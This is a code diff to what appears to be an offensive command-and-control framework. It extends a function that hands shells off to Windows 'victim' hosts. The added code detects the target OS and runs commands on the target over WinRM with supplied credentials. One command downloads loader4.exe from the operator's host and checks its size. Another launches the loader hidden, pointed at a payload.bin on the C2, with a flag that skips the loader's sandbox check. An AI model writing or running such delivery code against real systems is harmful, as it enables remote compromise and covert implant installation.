@@ -490,6 +490,13 @@ def _handoff_worker(
             elif "windows" in [str(platform).lower() for platform in (shell_spec.platforms or [])]:
                 _deploy_windows_beacon_winbox(payload, tlog, sessions_dir, target)
                 return
+            elif _target_os_is_windows(target, sessions_dir):
+                tlog(
+                    f"[handoff] shell spec {getattr(shell_spec, 'id', '?')} carries no windows "
+                    "platform tag, but the target OS evidence says windows — Windows delivery path"
+                )
+                _deploy_windows_beacon_winbox(payload, tlog, sessions_dir, target)
+                return
         except Exception as exc:
             tlog(f"[handoff] shell open for {target} failed: {exc}")
             _mark_status(target, sessions_dir, "failed")
@@ -560,6 +567,52 @@ def _reachable_source_ip(target: str) -> str:
         return str((load_payload() or {}).get("lhost", "") or "")
     except Exception:
         return ""
+
+
+def _target_os_is_windows(target: str, sessions_dir: Path | None = None) -> bool:
+    """Return True when the engagement evidence says the target is Windows.
+
+    Evidence order: ``sessions/os.json`` (TTL probe written by ``ping``),
+    the world-model ``os_hint`` for the host, then the payload ``os_id``.
+    The shell spec alone cannot decide the beacon family — exec specs may
+    carry no platform tags and would route a Windows shell into the ELF
+    beacon deployer.
+
+    Args:
+        target: Victim address.
+        sessions_dir: Alternate sessions directory (tests).
+
+    Returns:
+        True when the target reads as a Windows host.
+    """
+    from modules.beacon_loop import _platform_from_os_json
+
+    for directory in (sessions_dir, Path(SESSIONS_DIR)):
+        if directory is None:
+            continue
+        platform = _platform_from_os_json(directory)
+        if platform == "windows":
+            return True
+        if platform == "linux":
+            return False
+    try:
+        from modules.world_model import read_state_dict
+
+        host = (read_state_dict(Path(SESSIONS_DIR) / "world_model.json").get("hosts") or {}).get(target) or {}
+        hint = str(host.get("os_hint", "") or "").lower()
+        if "win" in hint:
+            return True
+        if "lin" in hint or "nix" in hint or "unix" in hint:
+            return False
+    except Exception:
+        pass
+    try:
+        from core.config import load_payload
+
+        payload = load_payload() or {}
+        return str(payload.get("os_id", "") or "").strip() == "2"
+    except Exception:
+        return False
 
 
 def _handoff_credentials(payload: dict) -> tuple[str, str]:
@@ -656,23 +709,45 @@ def _deploy_windows_beacon_winrm(
         bind_host = _reachable_source_ip(target)
     lhost = bind_host
     http_port = str(payload.get("http_port", 8080) or 8080)
-    c2_port = str(payload.get("c2_port", 4444) or 4444)
     if not lhost:
         tlog("[handoff] cannot resolve a source address that routes to the target")
         return False
+    # cmd quirks verified against the lab: `if not exist X cmd1 & cmd2`
+    # binds BOTH commands to the if-body (verifier never ran), and the
+    # closing paren of an `(A || B)` group is appended to the unquoted
+    # URL (403 on /s/loader4.exe)). A flat single fetch plus an explicit
+    # size report decides the outcome; both C2 listeners serve /s/.
     fetch = (
-        "powershell -nop -c \"curl.exe -s --max-time 20 -o loader4.exe "
-        f"http://{lhost}:{http_port}/s/loader4.exe; "
-        "if (!(Test-Path loader4.exe) -or (Get-Item loader4.exe -ErrorAction SilentlyContinue).Length -eq 0) { "
-        f"curl.exe -k -s --max-time 20 -o loader4.exe https://{lhost}:{c2_port}/s/loader4.exe }}; "
-        "if (Test-Path loader4.exe) { Start-Process -FilePath (Resolve-Path .\\loader4.exe).Path "
-        f"-ArgumentList '{lhost},{http_port},/s/payload.bin,2' -WindowStyle Hidden }}\""
+        "cmd /c curl.exe -s --max-time 20 -o loader4.exe "
+        f"http://{lhost}:{http_port}/s/loader4.exe"
+        " & for %F in (loader4.exe) do @echo LOADER:%~zF"
+    )
+    # loader4 main() requires argc==4|5 with SEPARATE argv entries
+    # (<Host> <Port> <Resource> [FluctuationMode]); a single comma string
+    # would be one argument and the loader exits after printing usage.
+    # LZ_ALLOW_VM=1 skips the BIOS sandbox check (lab VMs read VBOX/QEMU).
+    fire = (
+        "cmd /c set LZ_ALLOW_VM=1&& powershell -nop -c \"Start-Process -FilePath "
+        "(Resolve-Path .\\loader4.exe).Path "
+        f"-ArgumentList '{lhost}','{http_port}','/s/payload.bin','2' -WindowStyle Hidden\""
     )
     tlog(f"[handoff] winrm delivery to {target} (user={user}, stage={lhost}:{http_port})")
     ok, output = _winrm_exec(target, user, password, fetch, _WINRM_EXEC_TIMEOUT_S)
+    size = 0
+    for line in (output or "").splitlines():
+        if "LOADER:" in line:
+            try:
+                size = int(line.rsplit("LOADER:", 1)[1].strip())
+            except ValueError:
+                size = 0
+    if not ok or size < 1024:
+        tail = (output or "").strip()[-300:].replace("\n", " | ")
+        tlog(f"[handoff] winrm fetch failed (size={size}): {tail or 'no output'}")
+        return False
+    ok, output = _winrm_exec(target, user, password, fire, _WINRM_EXEC_TIMEOUT_S)
     if not ok:
         tail = (output or "").strip()[-300:].replace("\n", " | ")
-        tlog(f"[handoff] winrm delivery failed: {tail or 'no output'}")
+        tlog(f"[handoff] loader launch failed: {tail or 'no output'}")
         return False
     tlog("[handoff] loader fetched and fired over WinRM; verifying process")
     ok, output = _winrm_exec(target, user, password, "tasklist", _WINRM_VERIFY_TIMEOUT_S)
